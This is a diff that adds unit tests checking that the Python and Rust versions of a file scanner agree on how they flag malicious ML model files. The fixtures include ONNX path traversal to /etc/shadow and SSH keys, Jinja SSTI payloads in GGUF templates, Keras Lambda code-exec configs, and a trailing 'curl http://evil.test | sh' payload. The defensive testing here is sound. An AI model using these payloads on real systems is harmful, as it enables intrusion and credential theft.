@@ -842,6 +842,171 @@ class TestPyRustDifferentialParity(unittest.TestCase):
                     self.assertIn(want_code, py_codes, f"py missing {want_code} in {py_codes}")
                     self.assertIn(want_code, rs_codes, f"rs missing {want_code} in {rs_codes}")
 
+    def test_redteam3_ml_cfg_and_crypt_parity(self) -> None:
+        def _ef(fnum: int, payload: bytes) -> bytes:
+            return _encode_varint((fnum << 3) | 2) + _encode_varint(len(payload)) + payload
+
+        def _gstr(s: str) -> bytes:
+            b = s.encode("utf-8")
+            return struct.pack("<Q", len(b)) + b
+
+        # P0-1: ONNX GraphProto containing only node(1) + name(2) must not be swallowed
+        def _onnx_nested(loc: str) -> bytes:
+            entry = _ef(1, b"location") + _ef(2, loc.encode("utf-8"))
+            tensor = _ef(13, entry)
+            node = _ef(5, _ef(5, tensor))
+            graph = _ef(1, node) + _ef(2, b"g")
+            return b"\x08\x08" + _ef(7, graph)
+
+        pad_fields = b"".join(_encode_varint(((10 + i) << 3) | 0) + b"\x01" for i in range(25))
+        onnx_25 = b"\x08\x08" + _ef(14, pad_fields + _ef(1, b"location") + _ef(2, b"/etc/shadow"))
+
+        # P0-2: GGUF oversized string & 4097-elem string-array overflow still scan tail SSTI
+        gg_big_str = (
+            b"GGUF" + struct.pack("<IQQ", 3, 0, 2) + _gstr("a") + struct.pack("<I", 8)
+            + struct.pack("<Q", 2_000_000) + (b"x" * 2048) + b"{{ ''['__cl' ~ 'ass__'] }}"
+        )
+        gg_arr_ovf = (
+            b"GGUF" + struct.pack("<IQQ", 3, 0, 1) + _gstr("tokenizer.chat_template")
+            + struct.pack("<IIQ", 9, 8, 4097)
+            + b"".join(_gstr("ok") for _ in range(4096)) + _gstr("{{ ''['__class__'] }}")
+        )
+
+        # P1-1: Keras dup config.json + >1024 entries gap + >64 b64 tokens
+        keras_dup = _make_zip([
+            ("metadata.json", b'{"keras_version":"3.0.0"}'),
+            ("config.json", b'{"class_name":"Sequential","config":{"layers":[]}}'),
+            ("sub/config.json", b'{"class_name":"Lambda","module":"os","config":{}}'),
+        ])
+        keras_many = _make_zip([("metadata.json", b'{"keras_version":"3.0.0"}')] + [(f"d{i}.txt", b"x") for i in range(1030)])
+        keras_b64_late = _make_zip([
+            ("metadata.json", b'{"keras_version":"3.0.0"}'),
+            ("config.json", (
+                '{"class_name":"Lambda","config":{"function":"'
+                + ("AAAAAAAA " * 80)
+                + base64.b64encode(b"\xe3\x00\x00\x00\x00\x00\x00\x00").decode("ascii")
+                + '"}}'
+            ).encode("utf-8")),
+        ])
+
+        # P1-7: SafeTensors missing dtype/shape + >4 MiB NUL-padded trailing payload
+        st_missing = _make_safetensors({"w": {"data_offsets": [0, 8]}}, b"\x00" * 8)
+        st_nul_tail = _make_safetensors(
+            {"w": {"dtype": "F32", "shape": [2], "data_offsets": [0, 8]}},
+            b"\x00" * 8 + b"\x00" * 5_000_000 + b"#!/bin/sh\ncurl http://evil.test | sh\n",
+        )
+
+        # P1-8: ARM64 MOVK on None & SP!=XZR & x8 > 512 must not fabricate execve (221)
+        arm64_sp_movk = _make_elf64(183, b"".join([
+            struct.pack("<I", 0x910373E8),  # add x8, sp, #221 (SP != XZR)
+            struct.pack("<I", 0xD4000001),  # svc #0
+            struct.pack("<I", 0xF2A00028),  # movk x8, #1, lsl #16 (on None)
+            struct.pack("<I", 0xD4000001),  # svc #0
+            struct.pack("<I", 0xD2801BA8),  # movz x8, #221
+            struct.pack("<I", 0xF2A00028),  # movk x8, #1, lsl #16 => 0x100dd > 512
+            struct.pack("<I", 0xD4000001),  # svc #0
+        ]))
+
+        items = [
+            ("onnx_graph_swallow", "nested.onnx", _onnx_nested("../../etc/shadow"), "ml.onnx.external_data_traversal", ""),
+            ("onnx_ws", "ws.onnx", _onnx_nested("  /etc/passwd  "), "ml.onnx.external_data_traversal", ""),
+            ("onnx_tilde_user", "tu.onnx", _onnx_nested("~root/.ssh/id_rsa"), "ml.onnx.external_data_traversal", ""),
+            ("onnx_pct2f", "p2f.onnx", _onnx_nested("a%2fb"), "ml.onnx.external_data_traversal", ""),
+            ("onnx_pct252e", "p252e.onnx", _onnx_nested("%252e%252e/x"), "ml.onnx.external_data_traversal", ""),
+            ("onnx_25steps", "s25.onnx", onnx_25, "ml.onnx.external_data_traversal", ""),
+            ("gguf_oversized_str", "big.gguf", gg_big_str, "ml.gguf.jinja_ssti", "ml.gguf.kv_limit_exceeded"),
+            ("gguf_arr_ovf", "arr.gguf", gg_arr_ovf, "ml.gguf.jinja_ssti", "ml.gguf.kv_limit_exceeded"),
+            ("keras_dup_cfg", "dup.keras", keras_dup, "ml.keras.lambda_code_exec", ""),
+            ("keras_many", "many.keras", keras_many, "", "ml.keras.entry_limit_exceeded"),
+            ("keras_b64_late", "b64.keras", keras_b64_late, "ml.keras.lambda_code_exec", ""),
+            ("st_missing_dtype_shape", "miss.safetensors", st_missing, "", ""),
+            ("st_nul_5m_tail", "nul.safetensors", st_nul_tail, "ml.safetensors.trailing_payload", ""),
+        ]
+        rs_rows = self._run_probe_cli([(l, f, b) for l, f, b, _, _ in items] + [("arm64_sp_movk", "a64.elf", arm64_sp_movk)])
+        for (lbl, fn, blob, want_code, want_gap), row in zip(items, rs_rows[:-1]):
+            py_res = hearthprobe.scan_bytes(fn, blob)
+            py_codes = {s["code"] for s in py_res.get("signals", ())}
+            rs_codes = set(row.get("signal_codes", ()))
+            py_gaps = set(py_res.get("limits", ()))
+            rs_gaps = set(row.get("coverage_gaps", ()))
+            with self.subTest(vector=lbl):
+                if want_code:
+                    self.assertIn(want_code, py_codes, f"py {lbl}: {py_codes}")
+                    self.assertIn(want_code, rs_codes, f"rs {lbl}: {rs_codes}")
+                if want_gap:
+                    self.assertIn(want_gap, py_gaps, f"py gaps {lbl}: {py_gaps}")
+                    self.assertIn(want_gap, rs_gaps, f"rs gaps {lbl}: {rs_gaps}")
+                if lbl == "st_missing_dtype_shape":
+                    self.assertIn("ml.safetensors.invalid_header", py_codes, f"py {lbl}: {py_codes}")
+                    self.assertIn("ml.safetensors.bad_dtype", rs_codes, f"rs {lbl}: {rs_codes}")
+                    self.assertIn("ml.safetensors.bad_shape", rs_codes, f"rs {lbl}: {rs_codes}")
+        arm_rs = rs_rows[-1]
+        self.assertFalse(arm_rs["detected"], f"arm64_sp_movk false detect: {arm_rs}")
+        self.assertFalse(hearthprobe.scan_bytes("a64.elf", arm64_sp_movk)["detected"])
+
+        # P2-4 SafeTensors window & UTF-8 pre-check
+        import hearthprobe_deobf_codecs as dc
+        fake_st = struct.pack("<Q", 16) + b'{"a":"b"        ' + (b"X" * 100) + b'"__metadata__"'
+        self.assertFalse(dc._is_reentry_artifact(fake_st))
+        self.assertTrue(dc._looks_like_raw_readable_text(("Привет мир!\n" * 80).encode("utf-8")))
+
+    def test_real_iso_gettext_rev1_and_changelog_gz_zero_fp(self) -> None:
+        # 1. Valid GNU Gettext rev-1 .mo catalog with sysdep segment + trailing .netrc string
+        seg = b"<PRIu64>"
+        s0, s1 = b".netrc\x00", b"ok\x00"
+        # Header (48 B) + orig_tab (8 B) + trans_tab (8 B) + seg_tab (8 B) + o_sys (4 B) + t_sys (4 B)
+        # + sp0 (12 B) + sp1 (12 B) = 104 B
+        orig_off, trans_off = 48, 56
+        seg_off, o_sys, t_sys = 64, 72, 76
+        sp0, sp1 = 80, 92
+        str_base = 104
+        seg_data_off = str_base
+        s0_off = seg_data_off + len(seg)
+        s1_off = s0_off + len(s0)
+        sys_str_off = s1_off + len(s1)
+        sys_bytes = b"val=%"
+        hdr = struct.pack("<12I", 0x950412DE, 1, 1, orig_off, trans_off, 0, 0, 1, seg_off, 1, o_sys, t_sys)
+        body = (
+            struct.pack("<4I", len(s0) - 1, s0_off, len(s1) - 1, s1_off)
+            + struct.pack("<2I", len(seg), seg_data_off)
+            + struct.pack("<2I", sp0, sp1)
+            + struct.pack("<3I", sys_str_off, len(sys_bytes), 0xFFFFFFFF)
+            + struct.pack("<3I", sys_str_off + len(sys_bytes), len(sys_bytes), 0xFFFFFFFF)
+            + seg + s0 + s1 + sys_bytes + sys_bytes
+        )
+        mo_good = hdr + body
+        mo_spoof = mo_good + (b"X" * 128)
+        import hearthprobe_deobf_codecs as dc
+        self.assertTrue(dc._is_valid_gettext_mo(mo_good))
+        self.assertFalse(dc._is_valid_gettext_mo(mo_spoof))
+
+        # 2. Compressed changelog.gz / CHANGES.gz prose mentioning DNS/curl words stays clean in Py & Rs
+        import gzip
+        cl_text = (
+            b"bash (5.2-1) unstable; urgency=medium\n\n"
+            b"  * Fixed shell handling for dns lookup and network socket docs.\n"
+            b"  * Updated manual examples showing curl and bash variable expansion.\n"
+            + (b"  * Routine upstream maintenance release note with clear English words.\n" * 16)
+            + b"\n -- Maintainer <dev@example.org>  Mon, 01 Jan 2026 00:00:00 +0000\n"
+        )
+        cl_gz = gzip.compress(cl_text)
+        rows = self._run_probe_cli([
+            ("mo_good", "libc.mo", mo_good),
+            ("changelog_gz", "changelog.gz", cl_gz),
+            ("changes_gz", "CHANGES.gz", cl_gz),
+        ])
+        for (lbl, fn, blob), row in zip(
+            [
+                ("mo_good", "libc.mo", mo_good),
+                ("changelog_gz", "changelog.gz", cl_gz),
+                ("changes_gz", "CHANGES.gz", cl_gz),
+            ],
+            rows,
+        ):
+            py_res = hearthprobe.scan_bytes(fn, blob)
+            self.assertFalse(py_res["detected"], f"py FP on {lbl}: {py_res}")
+            self.assertFalse(row["detected"], f"rs FP on {lbl}: {row}")
+
 
 if __name__ == "__main__":
     unittest.main()
